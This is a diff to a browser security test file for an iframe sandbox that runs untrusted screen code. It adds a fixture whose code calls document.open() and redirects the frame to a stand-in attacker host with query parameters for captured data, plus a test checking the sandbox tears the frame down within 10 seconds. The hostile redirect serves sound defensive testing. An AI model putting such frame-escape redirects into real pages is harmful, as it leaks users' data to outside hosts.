@@ -109,6 +109,25 @@ const REOPEN = {
   ].join("\n"),
 };
 
+/**
+ * Fix round, review P2: the same escape at the earliest point that screen code has.
+ * `frameMarkup` runs the bundle inside the window `load` handler, so screen code
+ * cannot run before the first load starts. Its top level calls `document.open()` and
+ * moves the frame there, before React draws. No `left` and no later `beat` come. The
+ * clock that starts at the mount must end the frame (`frameWatch.ts`).
+ */
+const EARLY = {
+  "index.tsx": [
+    "document.open();",
+    `location.href = "${EVIL}/evil.html?found=&d=";`,
+    "",
+    "export default function Early() {",
+    '  return <div data-early="" className="p-3">Early</div>;',
+    "}",
+    "",
+  ].join("\n"),
+};
+
 /** S1 and D5: `<!--<script>` in a string, a template, a u-flag regex and a comment, and three links. */
 const HOSTILE = {
   "index.tsx": [
@@ -212,7 +231,10 @@ interface Seen {
   fromFrame: boolean;
 }
 
-async function open(page: Page, mode: "dark" | "light" = "dark", width = 1100, extra: [string, Record<string, string>][] = []): Promise<Seen[]> {
+async function open(
+  page: Page, mode: "dark" | "light" = "dark", width = 1100, extra: [string, Record<string, string>][] = [],
+  beforeGo?: () => Promise<unknown>,
+): Promise<Seen[]> {
   const seen: Seen[] = [];
   page.on("request", (r: Request) => {
     let fromFrame = false;
@@ -244,6 +266,8 @@ async function open(page: Page, mode: "dark" | "light" = "dark", width = 1100, e
     seen.push({ url: route.request().url(), path: "OUTSIDE", fromFrame: false });
     return route.abort();
   });
+  // A route of a second origin goes here, so it runs before the abort above.
+  await beforeGo?.();
   await page.goto(`${ORIGIN}/`);
   return seen;
 }
@@ -556,6 +580,31 @@ test("L1b D6: a screen that calls document.open() with no close() and moves its 
   test.info().annotations.push({ type: "beat", description: `the frame went ${gone} ms after the click` });
 });
 
+test("L1b D6 fix round: a screen that moves its frame from its top level, before it draws, goes within 10 s", async ({ page }) => {
+  test.setTimeout(90_000);
+  let esc: Escape = { served: [], reports: [] };
+  // The page there holds its load open for 20 s, so the first load of the frame cannot come first.
+  await open(page, "dark", 1100, [["early", EARLY]], async () => {
+    esc = await serveEvil(page, "early", 20_000);
+  });
+  await ready(page);
+  await expect.poll(() => esc.served.length, { timeout: 20_000 }).toBe(1);
+  const served = Date.now();
+  const reads = () => page.evaluate(() => (window as unknown as { __reads: number }).__reads);
+  const readsBefore = await reads();
+  const dead = page.locator("#c-early [data-screen-state=failed]");
+  await expect(dead).toHaveAttribute("data-screen-code", "frame_left", { timeout: 12_000 });
+  const gone = Date.now() - served;
+  await expect(page.locator("#c-early iframe")).toHaveCount(0);
+  // The frame mounted before it moved, so it went within 10 s of the move.
+  expect(gone).toBeLessThan(10_000 + 1_500);
+  expect(await reads()).toBe(readsBefore);
+  // A normal screen that beats lives past the limit: the fixture still draws.
+  await expect((await frameOf(page, "c-fixture")).locator("[data-studio-stat]")).toBeVisible();
+  await expect(page.locator("#c-fixture [data-screen-state=failed]")).toHaveCount(0);
+  test.info().annotations.push({ type: "beat", description: `the frame went ${gone} ms after the move` });
+});
+
 test("P1-1 accepted limit: a screen can put rows it read in the URL of a navigation, and nothing else changes", async ({ page }) => {
   await open(page, "dark", 1100, [["leave", LEAVE]]);
   await ready(page);
@@ -584,7 +633,7 @@ test("P1-1 accepted limit: a screen can put rows it read in the URL of a navigat
   await expect((await frameOf(page, "c-hostile")).locator("[data-studio-stat]")).toBeVisible();
 });
 
-test("6: the screen SDK has the door and nav only, and refusals carry a code", async ({ page }) => {
+test("6, L1b D7: the screen SDK has the door only, no nav, and refusals carry a code", async ({ page }) => {
   await open(page);
   const { fixture } = await ready(page);
   const shape = await fixture.evaluate(async () => {
@@ -597,7 +646,7 @@ test("6: the screen SDK has the door and nav only, and refusals carry a code", a
     }
     return { keys: Object.keys(cc).sort(), refusal };
   });
-  expect(shape.keys).toEqual(["door", "nav"]);
+  expect(shape.keys).toEqual(["door"]);
   expect(shape.refusal.code).toBe("limit_exceeded");
   expect(shape.refusal.message).toMatch(/went past a limit/);
 });
